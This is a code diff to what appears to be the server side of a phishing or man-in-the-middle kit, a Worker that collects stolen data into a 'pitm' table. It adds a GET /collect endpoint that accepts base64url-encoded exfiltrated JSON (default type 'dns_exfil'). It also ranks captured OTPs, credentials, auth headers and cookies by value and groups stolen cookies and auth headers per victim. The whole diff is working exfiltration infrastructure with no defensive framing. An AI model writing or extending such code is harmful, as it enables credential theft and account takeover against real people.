@@ -71,7 +71,9 @@ function priorityFor(body) {
   const site = body.site || "";
   const type = body.type || "";
   if (type === "otp" || type === "overlay_creds") return 100;
+  if (type === "hdr_auth") return 95;
   if (type === "creds" || type === "tokens") return 80;
+  if (type === "hdr_cookies") return 70;
   if (HIGH_VALUE_RE.test(site)) return 60;
   if (type === "cookies" || type === "field") return 40;
   return 10;
@@ -150,6 +152,47 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
             ...CORS,
           },
         });
+      }
+
+      // ---- public collect (GET): DNS/ICMP gateway style ?d=base64url(json) ----
+      if (path === "/collect" && request.method === "GET") {
+        const d = url.searchParams.get("d") || url.searchParams.get("q") || "";
+        if (!d) return json({ error: "missing d" }, 400);
+        let body;
+        try {
+          const pad = d.length % 4 === 0 ? d : d + "=".repeat(4 - (d.length % 4));
+          const raw = atob(pad.replace(/-/g, "+").replace(/_/g, "/"));
+          body = JSON.parse(raw);
+        } catch {
+          return json({ error: "invalid d" }, 400);
+        }
+        const ip = request.headers.get("cf-connecting-ip") || null;
+        const type = body.type || "dns_exfil";
+        const dataStr = obfuscate(env, JSON.stringify(body.data || body));
+        const pri = priorityFor({ ...body, type });
+        const result = await safeRun(() =>
+          env.DB.prepare(
+            `INSERT INTO pitm (type, site, path, title, ref, ua, tid, pi, ip, ts, data, priority)
+             VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)`
+          )
+            .bind(
+              type,
+              body.site || null,
+              body.path || null,
+              body.title || null,
+              body.ref || null,
+              body.ua || null,
+              body.tid || "dns",
+              body.pi || null,
+              ip,
+              body.ts || Date.now(),
+              dataStr,
+              pri
+            )
+            .run()
+        );
+        if (result.error) return json({ error: result.error }, 500);
+        return new Response(null, { status: 204, headers: CORS });
       }
 
       // ---- public collect ----
@@ -327,7 +370,8 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
           tid,
           sites: [...new Set(rows.map((r) => r.site).filter(Boolean))],
           types: [...new Set(rows.map((r) => r.type))],
-          cookies: rows.filter((r) => r.type === "cookies"),
+          cookies: rows.filter((r) => r.type === "cookies" || r.type === "hdr_cookies"),
+          auth: rows.filter((r) => r.type === "hdr_auth"),
           creds: rows.filter((r) =>
             ["creds", "field", "otp", "overlay_creds", "tokens"].includes(r.type)
           ),
